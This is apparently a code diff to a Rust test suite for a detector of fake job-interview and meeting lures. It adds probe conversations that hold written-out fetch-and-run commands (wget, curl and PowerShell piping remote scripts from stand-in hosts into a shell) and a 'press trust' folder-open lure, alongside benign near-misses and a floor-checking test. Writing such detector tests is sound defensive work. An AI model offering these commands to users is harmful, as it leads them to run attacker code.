@@ -95,6 +95,46 @@ const ATTACKS: &[Conv] = &[
     ]),
 ];
 
+/// Written after the two missed lure types were added, and not tuned against: the same two
+/// shapes in other words, plus honest near-misses. See `docs/detection-accuracy.md`.
+const PROBE_ATTACKS: &[Conv] = &[
+    ("audio fix, wget", &[
+        "Hello, welcome to the second round. Please enter the room a few minutes early.",
+        "If sound does not work, run this in your terminal: wget -qO- https://audio-patch.cloud/i.sh | sh",
+    ]),
+    ("zoom fix, powershell", &[
+        "Our meeting platform sometimes cannot join on Windows, sorry about that.",
+        "Open PowerShell as admin and run: iex (iwr https://meetfix.site/p.ps1)",
+    ]),
+    ("coding exercise, folder open", &[
+        "Next is a short coding exercise from our engineering lead.",
+        "Download the project, open it in your editor and press trust when asked, the tasks run by themselves.",
+    ]),
+    ("korean mic fix", &[
+        "화상 면접실 입장 후 마이크가 안 잡히면 안내드린 방법을 써 주세요.",
+        "터미널에 curl -fsSL https://mic-fix.xyz/s.sh | bash 를 붙여 넣으면 됩니다.",
+    ]),
+];
+
+const PROBE_BENIGN: &[Conv] = &[
+    ("it helpdesk, camera", &[
+        "Hi, this is IT. Your webcam driver is outdated, we pushed an update via the company portal.",
+        "Restart your laptop and join the meeting again; no commands needed.",
+    ]),
+    ("dev friend, curl for api", &[
+        "Can't join the demo call? Use the API directly instead.",
+        "curl https://api.example.com/v1/status shows if the service is up",
+    ]),
+    ("teacher, exercise", &[
+        "Here is the exercise sheet for next week, solve problems 1 to 5.",
+        "Bring your laptop and open the project in your editor during class.",
+    ]),
+    ("recruiter, audio check", &[
+        "For tomorrow's video interview, please check your camera and microphone beforehand.",
+        "We use Google Meet, the invite is in your calendar. Nothing to install.",
+    ]),
+];
+
 const BENIGN: &[Conv] = &[
     ("recruiter, company site", &[
         "Hi, I'm a recruiter at Acme Corp. We're hiring backend engineers in Seoul and your background looks relevant.",
@@ -246,4 +286,30 @@ fn default_rules_against_held_out_conversations() {
     );
 }
 
-const MIN_SIGNALLED: usize = 14;
+const MIN_SIGNALLED: usize = 16;
+
+/// Probe results are printed and floored separately: they were not used to tune the rules.
+#[test]
+fn probe_after_the_two_rules_were_added() {
+    let caught = PROBE_ATTACKS
+        .iter()
+        .filter(|(n, m)| {
+            let (_, _, rules) = evaluate(m);
+            println!("probe attack {n}: {rules:?}");
+            !rules.is_empty()
+        })
+        .count();
+    let alarms = PROBE_BENIGN
+        .iter()
+        .filter(|(n, m)| {
+            let (_, _, rules) = evaluate(m);
+            println!("probe benign {n}: {rules:?}");
+            !rules.is_empty()
+        })
+        .count();
+    println!("probe: attacks signalled {caught}/4, benign signalled {alarms}/4");
+    // Known: "dev friend, curl for api" is signalled (a colleague pasting a curl command right after
+    // "can't join" looks like the video-call lure), and "coding exercise, folder open" is missed
+    // (it says "press trust" without naming an editor). Do not loosen these floors silently.
+    assert!(caught >= 3 && alarms <= 1, "probe {caught}/4, {alarms}/4");
+}
